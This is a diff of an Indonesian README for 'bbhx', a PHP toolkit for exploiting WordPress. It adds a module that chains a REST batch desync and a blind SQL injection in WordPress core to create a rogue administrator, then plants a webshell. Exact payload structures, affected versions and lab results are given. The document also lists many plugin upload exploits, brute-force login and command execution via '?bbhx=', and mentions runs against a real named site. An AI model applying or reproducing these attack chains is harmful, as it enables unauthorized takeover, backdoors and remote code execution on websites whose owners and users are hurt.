@@ -1,8 +1,8 @@
 # bbhx — WordPress Exploit Toolkit
 
-**Versi:** `2.7.0`
+**Versi:** `2.8.0`
 **Bahasa:** PHP 8.1+ (CLI, multi-file: `bbhx.php` + `lib/*.php`)
-**Dites di:** Windows + PHP 8.2.12, WordPress 7.2 (lab lokal)
+**Dites di:** Windows + PHP 8.2.12, WordPress 7.0.1 (wp2shell, MySQL/MariaDB) & WordPress 7.2 (lab plugin, SQLite)
 **Metode:** recon → cari vuln → unauth / brute / login → **dapetin webshell PHP** → eksekusi command
 
 `bbhx` itu tool CLI buat ngetes keamanan WordPress: recon → cari vuln → dapetin akses (lewat plugin rentan tanpa kredensial, brute force, atau kredensial valid) → pasang webshell PHP kecil (`?bbhx=<command>`) → eksekusi command di server. Sejak **v2.5.0** kodenya di-split: `bbhx.php` cuma entry point (args + dispatch), logic-nya pecah jadi module-module di folder `lib/` biar gak pusing baca satu file raksasa.
@@ -23,7 +23,25 @@ Yang diambil dari pendekatan `php2shell` cuma **metodenya** — pola umum recon 
 
 ## Versi
 
-### v2.7.0 (rilis terakhir) — modul Gravity Forms + WP Rocket (CVE-2026-125812)
+### v2.8.0 (rilis terakhir) — modul core `wp2shell` (CVE-2026-63030 + CVE-2026-60137)
+
+- **Modul core unauth baru `wp2shell`** (`lib/mod-wp2shell.php`, fungsi prefix `w2s_`) — pre-auth RCE WordPress **core** 6.9.0–6.9.4 & 7.0.0–7.0.1 (fixed 6.9.5 / 7.0.2): gabungan **CVE-2026-63030** (REST batch route confusion) + **CVE-2026-60137** (SQLi `author__not_in` lewat parameter `author_exclude`):
+  - **Syarat target**: MySQL/MariaDB (query pakai `information_schema`, `@var`, `IF()`, hex literal `0x...`), object cache **non-persistent** (in-request), REST batch endpoint terbuka (`/wp-json/batch/v1` atau `/?rest_route=/batch/v1`), minimal 1 post/page published buat trigger oEmbed lokal. SQLite / persistent object cache / WAF → oracle gagal jujur (warning + return false).
+  - **Rantai** (port dari Metasploit `modules/exploits/multi/http/wp_batch_desync_rce.rb` ke PHP murni):
+    1. **Deteksi endpoint batch**: POST `{"requests":[]}` → `207 {"responses":[]}` (coba `/wp-json/batch/v1` dulu, fallback `/?rest_route=/batch/v1`).
+    2. **Blind oracle SQLi**: outer batch `{"requests":[{"method":"POST","path":"///"},{"method":"POST","path":"/wp/v2/posts","body":{"requests":[inner]}},{"method":"POST","path":"/batch/v1","body":{"requests":[]}}]}` → inner GET (`/wp/v2/widgets?author_exclude=<SQL>&per_page=500&orderby=none` carrier; blind pakai `/wp/v2/users?author_exclude=<SQL>`) ke-desync ke handler posts collection → scalar `author_exclude` masuk mentah ke `author__not_in` → `1=1` true / `1=2` false.
+    3. **Baca prefix + admin ID**: UNION ALL 23 kolom (schema `wp_posts`) → `WP_Post` palsu `post_title = marker + hex(value)` → `w2s_extract()`; prefix dari `information_schema.tables ... right(table_name,5)='users'`, admin ID dari `usermeta` capabilities `%administrator%`.
+    4. **Seed oEmbed**: cari URL post published (`w2s_find_embed_url()`: REST posts `link`, fallback `/?p=<id>`), forge post berisi 4 `[embed width="500" height="750"]<url>#<token>N[/embed]` → render bikin 4 post `oembed_cache` (key `md5(url . serialize(attrs))`), ID-nya dibaca lewat UNION.
+    5. **Poison graph 7 row** (`w2s_build_poison_rows()`): changeset future `customize_changeset` dengan `user_id` = admin asli + `nav_menu_item[<id>]` (`object_id` inner id) + 2 pasang parent cycle (`outer_id`/`inner_id`, status `parse`/`request`) → customizer publish changeset → `wp_set_current_user(admin)` → cycle kedua `do_action('parse_request')` → `rest_api_loaded()` replay `/batch/v1` sebagai admin → tail `POST /wp/v2/users` bikin administrator baru (`wp_svc_<8hex>`, password random, email `<user>@bbhx.local`).
+    6. **Konfirmasi**: `201` di nested `responses[1].body.responses`; fallback `wp_login()` akun baru. Kredensial masuk antrian login → `plugin zip upload` → `wp-content/plugins/bbhxshell/bbhxshell.php` (tipe `[admin baru via wp2shell]`).
+  - **Jujur**: kalau `201` gak kebaca & login gagal → warning "akun admin … tidak terkonfirmasi" + return false. **Efek samping permanen**: 4 post `oembed_cache` + 1 `customize_changeset` + 1 akun admin.
+  - **Deteksi versi core**: `vuln_db()['core']` sekarang punya entri `min`/`max`: 6.9.0–6.9.4 & 7.0.0–7.0.1 (CVE-2026-63030 + CVE-2026-60137, `SQLi -> RCE`) + 6.8.0–6.8.5 (CVE-2026-60137, `SQLi` doang); `vuln_hits()` dukung field `min`; `w2s_version_affected()` (chain RCE) & `w2s_version_sqli_only()` (6.8.x); di luar rentang modul gak dipanggil (`acquire_shell()` cek versi dulu).
+  - **Cek umum**: `misc_checks()['rest_batch']` (POST `{"requests":[]}` → `207` + `responses`); `cmd_vuln()` nampilin `REST batch endpoint aktif (/batch/v1) — core 6.9.0-6.9.4 / 7.0.0-7.0.1 = wp2shell`.
+  - **acquire_shell()**: blok wp2shell jalan setelah plugin unauth, sebelum ACF Extended/TEC; `$w2sCreds` digabung ke `$combos` dan label source `[admin baru via wp2shell]`.
+  - **selftest** nambah 4 cek (total **36 cek**): versi core + hit `min`/`max`, payload builders (`w2s_uri_encode`, row 23 kolom hex, outer+inner batch desync, oembed key/embed), poison graph 7 row `UNION ALL`, parser (`w2s_decode_union`, `w2s_nested_responses`, `w2s_batch_ok`).
+  - **Tes lab** (WordPress 7.0.1 + MariaDB 10.4 XAMPP, Apache 8081): plain (`?rest_route=/batch/v1`, `?p=1`) & pretty (`/wp-json/batch/v1`, `/hello-world/`) dua-duanya end-to-end — oracle SQLi → prefix `wp_` → admin ID 1 → 4 `oembed_cache` → admin `wp_svc_*` → login → plugin zip → `cmd whoami` OK. WP 7.2 (lab plugin lama) di luar rentang → `vuln` cuma nampilin info batch endpoint, modul skip. **Belum dites**: SQLite, persistent object cache, WordPress 6.9.x, 6.8.x SQLi-only, multisite, situs tanpa post published, target di balik WAF.
+
+### v2.7.0 — modul Gravity Forms + WP Rocket (CVE-2026-125812)
 
 - **Modul unauth baru `gravityforms`** — upload file tanpa login lewat form Gravity Forms yang punya field **File Upload** (fitur lama GF; gate ekstensi beda per versi):
   - **Discovery**: `bbhx_page_urls()` → halaman yang memuat `gform` → `gf_parse_forms()` ambil `form_id` (`data-formid`), `action`, hidden input (`state_<form>` dll), isian required (dummy heuristik), field file (`input_<N>` single **atau** div plupload `gform_multifile_upload_<form>_<field>` + `data-settings` JSON: endpoint `/?gf_page=<upload_slug>`, `multipart_params` + nonce `_gform_file_upload_nonce_<form>_<field>`, `filters`, `disallowed_extensions`). Hash direktori form `<form_id>-<wp_hash>` diambil dari `state_<form>` (base64 JSON publik di halaman) — URL mendarat deterministik.
@@ -353,9 +371,10 @@ php bbhx.php selftest
    1. **Cache** — shell lama di state file masih hidup? pakai itu.
    2. **elFinder unauth (wp-file-manager ≤ 6.8, CVE-2020-25213)** — `cmd=open` ke `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` buat dapet `cwd.hash` + `cwd.url`, lalu `cmd=upload` ke root volume (`lib/files/`). Fallback bikin subfolder `bbhx` via `cmd=mkdir`.
    3. **Plugin unauth lain** (semua tanpa kredensial, dicoba kalau plugin terdeteksi): `simple-file-list` ≤ 4.2.2, `revslider` ≤ 3.0.95, `wp-symposium` ≤ 14.11, `pro-elements` / `elementor-pro` ≤ 4.2.1, `forminator` ≤ 1.56.1, `ninja-forms-uploads` ≤ 3.3.26, `activitypub` ≤ 9.4.3, `gravityforms` (semua versi; `.php` cuma mendarat kalau gate mimes lolos), `wp-rocket` ≤ 3.24.1 (dua terakhir butuh **payload server** bbhx — ActivityPub `php -S`, WP Rocket TLS; lihat Catatan per modul). Detail di [Modul unauth](#modul-unauth-tanpa-kredensial).
+   3a. **WordPress core `wp2shell` (CVE-2026-63030 + CVE-2026-60137)** — kalau versi WP 6.9.0–6.9.4 atau 7.0.0–7.0.1: REST batch desync + blind SQLi `author__not_in` → baca prefix/admin ID → seed 4 `oembed_cache` → forge 7 row changeset/parent cycle → `parse_request` re-entry sebagai admin → `POST /wp/v2/users` → **bikin user administrator baru** tanpa login. Kredensialnya dipakai di tahap login berikutnya.
    3b. **ACF Extended ≤ 0.9.1.1 (CVE-2025-13486)** — cari halaman yang bocorin nonce `acf.data` → `POST admin-ajax.php` `form[render]=wp_insert_user` → **bikin user administrator baru** tanpa login. Kredensialnya dipakai di tahap login berikutnya (jadi bukan shell langsung).
    3c. **The Events Calendar ≤ 6.17.3 (CVE-2026-78006/78159)** — komentar anonymous di halaman event isinya block `wp:legacy-widget` → moderation-preview → `do_blocks()` + forged `wp_hash` → gadget `Lazy_Post_Collection` (`array_map('wp_update_user', ...)`) / callable `classes` map → **reset password admin** tanpa login. Kredensialnya (admin + password hasil reset) dipakai di tahap login berikutnya.
-   4. **Login** (kredensial `-U/-P` atau akun admin hasil ACF Extended / The Events Calendar), lalu coba berurutan:
+   4. **Login** (kredensial `-U/-P` atau akun admin hasil wp2shell / ACF Extended / The Events Calendar), lalu coba berurutan:
       - **REST media upload** — `POST /?rest_route=/wp/v2/media` + `X-WP-Nonce` (normalnya ditolak WP karena mime `.php` gak diizinkan; tetap dicoba kalau-kalau ada filter mime).
       - **Plugin zip upload** — zip plugin `bbhxshell` lewat `plugin-install.php?tab=upload` → `update.php?action=upload-plugin` → shell di `wp-content/plugins/bbhxshell/bbhxshell.php`.
       - **Theme editor** — `theme-editor.php`: inject snippet shell setelah `<?php`. **Tema non-aktif dicoba dulu** (lebih aman + gak kena loopback check WP).
@@ -367,10 +386,11 @@ php bbhx.php selftest
 
 ## Modul unauth (tanpa kredensial)
 
-Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat shell diverifikasi `?bbhx=echo BBHX_OK`. Pengecualian: `acf-extended` dan `the-events-calendar` gak upload shell langsung — dua-duanya **bikin/reset akun administrator** dulu (auth bypass), lalu akun itu dipakai di tahap login + pasang shell.
+Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **sebelum** jalur login. Jadi `shell` / `exploit` / `cmd` tanpa `-U/-P` bisa dapet shell kalau pluginnya ada. Tiap kandidat shell diverifikasi `?bbhx=echo BBHX_OK`. Pengecualian: **wp2shell** (core), `acf-extended`, dan `the-events-calendar` gak upload shell langsung — semuanya **bikin/reset akun administrator** dulu (auth bypass), lalu akun itu dipakai di tahap login + pasang shell.
 
-| Plugin | Rentan | CVE | Endpoint | Shell mendarat di |
+| Plugin / target | Rentan | CVE | Endpoint | Shell mendarat di |
 |---|---|---|---|---|
+| **WordPress core (`wp2shell`)** | 6.9.0–6.9.4, 7.0.0–7.0.1 (fixed 6.9.5/7.0.2) | CVE-2026-63030 + CVE-2026-60137 | `POST /wp-json/batch/v1` atau `/?rest_route=/batch/v1` — outer/inner batch desync → SQLi `author_exclude` → UNION 23 kolom `wp_posts` → seed 4 `oembed_cache` → forge changeset + parent cycle → `parse_request` re-entry admin → `POST /wp/v2/users` | **bukan shell:** bikin administrator `wp_svc_<8hex>`; login → plugin zip upload → `wp-content/plugins/bbhxshell/bbhxshell.php` |
 | `wp-file-manager` | ≤ 6.8 | CVE-2020-25213 | `wp-content/plugins/wp-file-manager/lib/php/connector.minimal.php` (elFinder `cmd=open` → `cmd=upload`) | `wp-content/plugins/wp-file-manager/lib/files/<shell>` |
 | `simple-file-list` | ≤ 4.2.2 | CVE-2020-36847 | `wp-content/plugins/simple-file-list/ee-upload-engine.php` (upload `.png`) → `ee-file-engine.php` (rename ke `.php`) | `wp-content/uploads/simple-file-list/<nama-random>.php` |
 | `revslider` | ≤ 3.0.95 | CVE-2014-9735 | `wp-admin/admin-ajax.php` → `action=revslider_ajax_action`, `client_action=update_plugin`, `update_file=@zip` | `wp-content/plugins/revslider/temp/update_extract/revslider/<shell>` |
@@ -466,14 +486,23 @@ Semua plugin di `vuln_db()` punya jalur unauth yang dicoba `acquire_shell()` **s
   - **Rantai**: GET homepage → `wpr_beacon_data()` (kalau gak ada, cari halaman lain di `bbhx_page_urls()`) → POST `admin-ajax.php` `action=rocket_beacon` + `results={"preload_fonts":["<base>/p.css?x=//fonts.googleapis.com/css2?family=Pwn.<ext>"]}` (query `x=` bikin `pathinfo` = ext font + `is_google_font_url` match) → row `wp_wpr_preload_fonts` → render ulang halaman → parse `<link ... data-wpr-hosted-gf-parameters ... href=".../css/<hash>.css">` → `wpr_font_url_from_css()` ganti `/css/...` jadi `/fonts/<shell>` → `verify_shell`. Fallback probe `/wp-content/cache/fonts/{1,2,3}/google-fonts/fonts/<shell>`.
   - **Gotcha lab**: (a) homepage yang udah di-cache WPR (`advanced-cache.php` readfile+exit) dan cache dibuat SEBELUM row beacon ada → link gak pernah muncul → hapus cache dir / purge dulu, baru rerun; (b) kalau semua URL cacheable udah punya row beacon untuk semua factory, beacon gak disuntik lagi (`optimization_applied`) → nonce basi; ambil dari halaman lain atau purge row; (c) di plain permalink lab, halaman `?page_id=N` di-skip WPR (query string) → beacon/cache cuma jalan di path cacheable (`/`); (d) beacon POST sukses dibales JSON `{"success":true,...}` walaupun `analytics_enabled=0`.
   - **Efek samping**: row `wp_wpr_preload_fonts` per (url,is_mobile) + file cache `wp-content/cache/fonts/<blogid>/google-fonts/{css,fonts}/` (termasuk shell `.php`) + cert/key temp. **Belum dites**: target dengan `https_ssl_verify` strict (cert valid), `--wpr-url` dari mesin lain, cache root di-define di luar `wp-content/cache`, situs pretty permalink dengan banyak halaman (baru lab plain permalink).
+- **wp2shell — WordPress core 6.9.0–6.9.4 / 7.0.0–7.0.1 (CVE-2026-63030 + CVE-2026-60137)** — satu-satunya modul yang nyasar **core**, bukan plugin:
+  - **Syarat target**: MySQL/MariaDB, object cache non-persistent (in-request), REST batch endpoint terbuka (selalu ada di core rentan kecuali dimatikan plugin), ada post/page published buat oEmbed lokal. SQLite (lab plugin lama) / Redis/Memcached persistent cache → `author_exclude` SQLi gak kena / oracle gagal → warning jujur.
+  - **Endpoint**: `w2s_negotiate()` coba pretty `/wp-json/batch/v1` dulu (butuh permalink pretty + `.htaccess`/rewrite), fallback plain `/?rest_route=/batch/v1`. Dua-duanya dites di lab (pretty pakai `.htaccess` + `rewrite_rules` di-flush).
+  - **Kenapa `.php`/admin bisa kebikin**: `POST /batch/v1` nested bikin `WP_REST_Request` dalam di-dispatch ulang; `///` primer + body `requests` bikin outer POST `/wp/v2/posts` ke-desync ke handler `/batch/v1` → inner GET (`/wp/v2/widgets` atau `/wp/v2/users` dengan `author_exclude=<SQL>`) ke-desync ke handler posts collection → `author_exclude` skalar masuk mentah ke `author__not_in` → `UNION ALL` 23 kolom `wp_posts` → `WP_Post` palsu + object cache in-request ke-priming. Query scalar (prefix, admin ID, ID `oembed_cache`) diambil lewat forged row `post_title = concat(marker, hex(value))`.
+  - **Poison graph**: 7 row `UNION ALL` — `customize_changeset` future (`user_id` admin asli, `nav_menu_item[<id>]` `object_id` inner id) + 2 pasang parent cycle (`outer_id`/`inner_id`, status `parse`/`request`). Customizer publish changeset → `wp_set_current_user(admin)` → cycle kedua `do_action('parse_request')` → `rest_api_loaded()` replay `/batch/v1` sebagai admin → tail `POST /wp/v2/users` (body `username`/`password`/`email`/`roles:["administrator"]`) bikin admin baru `wp_svc_<8hex>`.
+  - **Konfirmasi**: cari `status:201` di `responses[1].body.responses`; kalau gak kebaca (mis. re-entry `die()`), fallback `wp_login()` akun baru. Gagal dua-duanya → warning + return false (gak ngaku admin dibuat).
+  - **Lab**: WordPress 7.0.1 + MariaDB 10.4 (XAMPP, Apache 8081, PHP 8.2.12) — sukses di plain (`?rest_route=/batch/v1`) dan pretty (`/wp-json/batch/v1`) permalink; `acquire_shell()` lanjut login → plugin zip → `bbhxshell/bbhxshell.php`; `cmd whoami` → `msi\bravo`; `vuln` nampilin hit core + info batch aktif. Butuh Apache (bukan `php -S`) karena oEmbed lokal butuh loopback request ke diri sendiri (`php -S` single-thread deadlock).
+  - **Belum dites**: SQLite, persistent object cache, WordPress 6.9.x, 6.8.x SQLi-only (belum ada jalur RCE tanpa batch desync), multisite, situs tanpa post published, target di balik WAF.
 - **Deteksi versi** — `simple-file-list`, `wp-symposium`, `wp-file-manager`, `elementor-pro`, `forminator` (khusus Forminator: changelog pertama di `readme.txt`), `ninja-forms-uploads`, `acf-extended`, `the-events-calendar`, `activitypub`, `wp-rocket` dari `readme.txt`; `pro-elements` `readme.txt`-nya 0 byte → versi diambil dari `changelog.txt` (heading pertama: `#### 4.1.0 - 2026-05-26`); `gravityforms` premium gak punya `readme.txt` → `change_log.txt` (heading `### X | tanggal`); `revslider` premium gak punya `readme.txt` → `release_log.txt` atau header `revslider.php`. `wp-rocket` versi + bukti terpasang dari `<meta name="generator" content="WP Rocket X" data-wpr-features="...">` di halaman. File penanda non-`readme.txt`: `probe_plugin_statics()` (statis) & `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200 — di server nginx yg deny `.php` di `wp-content`, file penanda `.php` balas 403 dan **tidak** dihitung biar gak false positive; `gravityforms.php` & `wp-rocket.php` masuk map ini).
 
 ### Hasil tes lab lokal
 
-Lab: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **tanpa `-U/-P`**:
+Lab plugin: WordPress 7.2 + SQLite, PHP 8.2.12, `php -S 127.0.0.1:8080`. Semua tes **tanpa `-U/-P`**:
 
 | Plugin | Versi diuji | Sumber plugin | Hasil |
 |---|---|---|---|
+| **WordPress core (`wp2shell`)** | 7.0.1 (MariaDB 10.4, Apache 8081) | WP core 7.0.1 asli (XAMPP) | `vuln` hit CVE-2026-63030 + CVE-2026-60137 + info batch; `shell` **tanpa `-U/-P`** → SQLi oracle → prefix `wp_` → admin ID 1 → 4 `oembed_cache` → administrator baru `wp_svc_<8hex>` → login → plugin zip → `wp-content/plugins/bbhxshell/bbhxshell.php` (tipe `[admin baru via wp2shell]`), `cmd whoami` → `msi\bravo`. Dites 2x: plain (`?rest_route=/batch/v1`, trigger `?p=1`) & pretty (`/wp-json/batch/v1`, trigger `/hello-world/`). WP 7.2 (SQLite, lab plugin) di luar rentang → modul skip, `vuln` cuma info batch |
 | `wp-file-manager` | 6.0 | downloads.wordpress.org | `vuln` hit CVE-2020-25213; `exploit` → `SHELL OK [elfinder (wp-file-manager)]`; `cmd` jalan |
 | `simple-file-list` | 4.2.2 (aktif) | downloads.wordpress.org | `vuln` hit CVE-2020-36847; `shell` → `[simple-file-list (png -> php rename)]`; `cmd`, `exploit`, `--json` jalan |
 | `revslider` | 2.3.91 (aktif) | bundle tema Avada lama (`dev-ext/Avada-Theme` di GitHub) | `vuln` hit CVE-2014-9735; `shell` → `[revslider (update_plugin zip)]`; `cmd` jalan |
@@ -530,6 +559,12 @@ Catatan jujur soal tes:
   - **TLS/openssl di Windows**: `openssl_pkey_new()` gagal `No such process` kalau default `openssl.cnf` PHP gak ada → modul nyari kandidat `openssl.cnf` (XAMPP: `C:/xampp/php/extras/ssl/openssl.cnf`) dan **config yang sama** harus dikirim ke `openssl_csr_new`/`openssl_csr_sign`/`openssl_pkey_export_to_file`; cert di-cache 30 hari.
   - **Cleanup**: `ap_kill()` di Windows sekarang `taskkill /F /T` **sebelum** `proc_close` — sebelumnya taskkill setelah parent mati gagal ngebunuh anak `php -S`/TLS server → orphan nyangkut di port 443/80 (ketemu di lab). Modul juga ngecek `/p.css` dulu: orphan yang masih serve payload dipakai ulang, bukan spawn baru.
   - **Belum dites**: target `https_ssl_verify` ketat (butuh cert valid), `--wpr-url` manual, situs pretty permalink dengan banyak halaman, cache root di luar `wp-content/cache`.
+- `wp2shell` di lab = **WordPress 7.0.1 asli + MariaDB 10.4.32 (XAMPP MySQL)** di `127.0.0.1:8081` via Apache (bukan `php -S`: oEmbed lokal butuh loopback request ke diri sendiri → `php -S` single-thread deadlock). Catatan:
+  - **Bug yang ketemu di lab**: row pemicu `[embed]` awalnya pakai URL polos (tanpa `#<token>1`) → key `md5(url . serialize(attrs))` gak cocok dengan `oembed_cache` yang di-seed (`md5(url#tokenN ...)`) → `parse_request` re-entry gak pernah ke-trigger; fix: `w2s_build_poison_rows(..., $embedUrl . '#' . $token . '1')`.
+  - **Pretty permalink**: lab default plain (`?rest_route=/batch/v1`); buat tes pretty harus set `permalink_structure=/%postname%/`, hapus cache `rewrite_rules`, flush (`wp rewrite flush`), dan tulis `.htaccess` WordPress manual (wp-cli di lab gak bisa nulis `.htaccess`).
+  - **State/cache**: hapus state `bbhx_state_<md5(url)>.json` + folder `wp-content/plugins/bbhxshell/` sebelum run ulang biar beneran ngulang dari nol (bukan pakai cache shell lama).
+  - **Oracle**: `w2s_oracle()` bandingin `1=1` (harus true) vs `1=2` (harus false) via blind payload `GET /wp/v2/users?author_exclude=<SQL>`; query berat (UNION 23 kolom, `information_schema`) di lab ~1–3 dtk per request di Apache lokal, aman dengan `--timeout 60`.
+  - **Belum dites**: SQLite, persistent object cache (Redis/Memcached), WordPress 6.9.x, 6.8.x SQLi-only, multisite, situs tanpa post published, WAF, pretty permalink di nginx (rewrite beda).
 
 ### Hasil tes target asli (usbypkp.ac.id)
 
@@ -556,13 +591,13 @@ Bukan lab — target beneran yang lo punya (nggak diubah apa-apa, cuma baca + su
 ## Output JSON (`--json`)
 
 - Stdout cuma JSON valid; pesan debug (`--debug`) ke stderr.
-- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`, `activitypub` (kalau jalur ActivityPub kepakai: `payload`, `port`, `rung`, `shell`, `comments`, `cached`), `gravityforms` / `wprocket` (kalau modul GF/WP Rocket kepakai — `gravityforms`: `form`, `mode`, `name`, `shell` / `landed`; `wprocket`: `beacon_url`, `css`, `font`, `server`, `shell`, `executed`); `cmd` → `cmd`.
+- Key tergantung action, mis. `scan` → `tool`, `target`, `wp`, `plugins`, `themes`, `users`, `uploads`, `checks`, `vulns`, `wp_file_manager`; `shell` → `target`, `shell`, `pe_upload`, `activitypub` (kalau jalur ActivityPub kepakai: `payload`, `port`, `rung`, `shell`, `comments`, `cached`), `gravityforms` / `wprocket` / `wp2shell` (kalau modulnya kepakai — `gravityforms`: `form`, `mode`, `name`, `shell` / `landed`; `wprocket`: `beacon_url`, `css`, `font`, `server`, `shell`, `executed`; `wp2shell`: `endpoint`, `prefix`, `admin_id`, `oembed_ids`, `user`, `admin_url`); `cmd` → `cmd`.
 - `pe_upload` cuma muncul kalau jalur Elementor Forms kepakai: `{ "ext": "php", "status": "shell" | "found-noexec", "url": "...", "probes": 8790, "secs": 7.9 }`.
 - Contoh:
 
 ```json
 {
-  "tool": { "name": "bbhx", "version": "2.5.0" },
+  "tool": { "name": "bbhx", "version": "2.8.0" },
   "target": "http://127.0.0.1:8080",
   "shell": {
     "url": "http://127.0.0.1:8080/wp-content/uploads/elementor/forms/6b35102e27264.php",
@@ -648,6 +683,12 @@ rm -f /tmp/bbhx_*
   - Butuh option `auto_preload_fonts` + `host_fonts_locally` ON dan halaman cacheable yang ngeluarin `rocket_beacon_data`. Homepage yang di-cache WPR sebelum row beacon ada → link gak muncul → **purge cache dulu / rerun**. Kalau semua URL cacheable udah punya row beacon, beacon gak disuntik lagi.
   - `--wpr-url` = base server manual; server harus serve `/p.css` (CSS dengan `url(https://<host>/<shell>)`) + `/<shell>` (payload PHP) lewat HTTPS.
   - Efek samping: row `wp_wpr_preload_fonts` per (url,is_mobile) + file cache di `wp-content/cache/fonts/<blogid>/google-fonts/{css,fonts}/` (termasuk shell `.php`).
+- **wp2shell — WordPress core 6.9.0–6.9.4 / 7.0.0–7.0.1 (CVE-2026-63030 + CVE-2026-60137)**:
+  - Butuh **MySQL/MariaDB** + object cache non-persistent + REST batch endpoint terbuka + minimal 1 post/page published (oEmbed lokal). SQLite / persistent cache / WAF → oracle gagal → modul lapor jujur, gak maksa.
+  - **Efek samping permanen**: 4 post `oembed_cache` (post_name = `md5(url#token . serialize(attrs))`) + 1 post `customize_changeset` + 1 akun administrator `wp_svc_<8hex>` (email `<user>@bbhx.local`, password random). Password ditampilin di output run — catat kalau butuh login manual.
+  - Kalau `201` dari nested batch gak kebaca (re-entry `die()`), konfirmasi lewat `wp_login()`; kalau dua-duanya gagal → warning, gak ngaku admin dibuat.
+  - Di luar rentang versi (mis. 7.2, 6.9.5+, 7.0.2+) modul gak dipanggil; 6.8.0–6.8.5 cuma di-flag sebagai SQLi (belum ada jalur RCE tanpa batch desync).
+  - Pretty permalink butuh rewrite `.htaccess`/nginx yang normal; kalau 404 → otomatis fallback ke `?rest_route=/batch/v1`.
 - **Shell bisa ketinggalan di server** kalau verifikasi gagal (mis. zip revslider udah ekstrak tapi koneksi putus) — selalu bersih-bersih manual setelah tes.
 - **`brute` tanpa `-P`** pakai daftar password umum bawaan; tanpa `-U` pakai user `admin`.
 - **JSON mode**: kalau `shell` / `exploit` gagal total, tool langsung exit 1 tanpa output JSON (record `shell: null` gak sempat dicetak). Kalau sukses, stdout cuma JSON valid.
@@ -667,6 +708,7 @@ rm -f /tmp/bbhx_*
   - `wp-content/uploads/elementor/forms/*.php` (hasil exploit PRO Elements / Elementor Pro; folder + `index.php`/`.htaccess`-nya biarin aja kalau formnya masih dipakai)
   - `wp-content/uploads/forminator/<form_id>_<hash>/uploads/*.php` + file dummy `*.png` (hasil exploit Forminator; di WordPress asli file ini juga muncul sebagai attachment Media, hapus lewat Media Library / `wp post delete <id> --force` biar bersih)
   - `wp-content/<shell>.php` (hasil traversal Ninja Forms File Uploads ≤ 3.3.24) atau `wp-content/uploads/ninja-forms/tmp/<shell>.pht` / `.phtml` / `.php` + folder `wp-content/uploads/ninja-forms/` (hasil NFU ≤ 3.3.26; kalau folder tmp gak dipakai form lain, hapus aja sekalian, tapi `.htaccess`-nya dibikin ulang plugin kalo upload lagi)
+- Modul wp2shell (core): (a) **akun admin `wp_svc_<8hex>`** — `wp user delete <login> --reassign=1` / wp-admin → Users; (b) **4 post `oembed_cache`** hasil seed (`post_type='oembed_cache'`, `post_name` = md5 key) + **1 post `customize_changeset`** (`post_type='customize_changeset'`, `post_status='future'`) — `DELETE FROM wp_posts WHERE ID IN (...)` + `wp_postmeta` (atau via `wp post delete <id> --force`); (c) shell `wp-content/plugins/bbhxshell/bbhxshell.php` (kalau lanjut plugin zip) — hapus folder plugin seperti biasa.
 - Akun admin yang dibikin modul ACF Extended (`bbhx_<6hex>`, role administrator): hapus lewat `php wp-cli.phar user delete <login>` atau wp-admin → Users (plus konten yang sempat dibuat akun itu kalau ada).
 - Modul The Events Calendar: (a) **password admin ID 1–3 ke-reset** (rantai A) — balikin kalau perlu; (b) **komentar `bbhx-<token>`** nempel di post event yang dipake delivery — hapus lewat `wp comment delete <id> --force` / Comments di wp-admin kalau mau bersih.
 - Modul ActivityPub: (a) **komentar `bbhx-ap*`** nempel di post yang dipake delivery — hapus lewat `wp comment delete <id> --force`; (b) **file cache** `wp-content/uploads/activitypub/emoji/<host>/*.php` (+ foldernya kalau kosong); (c) **proses payload server** (`php -S` port 80/8080) — kadang nyangkut sebagai orphan setelah run (serve payload sama; `taskkill` kalau ganggu); (d) temp `bbhx_ap_router.php` / `bbhx_ap_server.log` (dihapus pas stop; orphan bisa ninggalin).
@@ -689,13 +731,16 @@ DB bawaan ada di fungsi `vuln_db()` dalam `lib/recon.php` — formatnya array:
 ],
 ```
 
-Entri cocok kalau versi terdeteksi `<= max` (`version_compare`). Daftar plugin yang di-probe (selain yang kelihatan di HTML) ada di `probe_plugin_slugs()`; file penanda plugin ada di `probe_plugin_statics()` (statis: readme / changelog / license / release_log) dan `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200).
+Entri cocok kalau versi terdeteksi `<= max` (`version_compare`); opsional `min` (cocok kalau `ver >= min`). Daftar plugin yang di-probe (selain yang kelihatan di HTML) ada di `probe_plugin_slugs()`; file penanda plugin ada di `probe_plugin_statics()` (statis: readme / changelog / license / release_log) dan `probe_plugin_files()` (file utama `.php`, cuma dihitung kalau code 200).
 
-Isi bawaan **v2.5.0**:
+Isi bawaan **v2.8.0**:
 
 | Target | Versi rentan | CVE | Keterangan |
 |---|---|---|---|
 | WordPress core | ≤ 4.7.1 | CVE-2017-5487 | REST API content injection |
+| WordPress core | 6.8.0 – 6.8.5 | CVE-2026-60137 | SQLi `author__not_in` lewat `author_exclude` (SQLi doang; belum ada jalur RCE tanpa batch desync) |
+| WordPress core (`wp2shell`) | 6.9.0 – 6.9.4 | CVE-2026-63030 + CVE-2026-60137 | REST batch route confusion + SQLi `author__not_in` → bikin administrator unauth (fixed 6.9.5) |
+| WordPress core (`wp2shell`) | 7.0.0 – 7.0.1 | CVE-2026-63030 + CVE-2026-60137 | sama (fixed 7.0.2) |
 | `wp-file-manager` | ≤ 6.8 | CVE-2020-25213 | elFinder unauth upload |
 | `simple-file-list` | ≤ 4.2.2 | CVE-2020-36847 | upload `.png` → rename `.php`, unauth |
 | `revslider` | ≤ 3.0.95 | CVE-2014-9735 | `update_plugin` zip upload, unauth |
@@ -731,6 +776,7 @@ bbhx/
 │  ├─ mod-activitypub.php # modul unauth: ActivityPub (CVE-2026-131965) emoji cache upload + payload server
 │  ├─ mod-gravityforms.php # modul unauth: Gravity Forms (CVE-2026-19513) form File Upload -> polyglot/php
 │  ├─ mod-wprocket.php # modul unauth: WP Rocket (CVE-2026-125812) beacon font + payload server TLS
+│  ├─ mod-wp2shell.php # modul core unauth: WP2Shell (CVE-2026-63030 + CVE-2026-60137) REST batch desync + SQLi -> admin baru
